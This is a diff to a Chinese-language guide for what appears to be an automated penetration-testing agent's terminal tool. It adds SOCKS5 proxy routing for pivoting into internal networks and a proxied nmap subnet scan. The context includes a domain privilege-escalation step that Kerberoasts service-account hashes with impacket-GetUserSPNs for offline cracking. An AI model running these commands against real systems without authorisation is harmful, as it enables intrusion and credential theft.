@@ -52,6 +52,10 @@ t.send_keys(sid, "uname -r", enter=True)
 
 ## 域环境提权路径
 ```python
+# 如果目标在内网，先配置路由：
+# t.configure_route(proxies=[{"type": "socks5", "host": "127.0.0.1", "port": 1080}])
+# 然后用 t.send_keys_routed() 替换 t.send_keys()
+
 # 1. Kerberoasting → 服务账户哈希离线破解
 t.send_keys(sid, "impacket-GetUserSPNs corp.local/user:pass -dc-ip <DC_IP> -request", enter=True)
 
@@ -84,8 +88,13 @@ t = toolset.terminal
 # 创建终端会话
 sid = t.new_session()
 
-# 执行命令（enter=True 自动回车）
+# 普通模式 — 直连执行命令
 output = t.send_keys(sid, "nmap -sV -sC 10.0.0.1", enter=True)
+print(output)
+
+# 路由模式 — 先配置代理链，再用 send_keys_routed
+t.configure_route(proxies=[{"type": "socks5", "host": "127.0.0.1", "port": 1080}])
+output = t.send_keys_routed(sid, "nmap -sT -Pn 10.0.2.0/24", enter=True)
 print(output)
 
 # 等待命令完成后重新读取输出
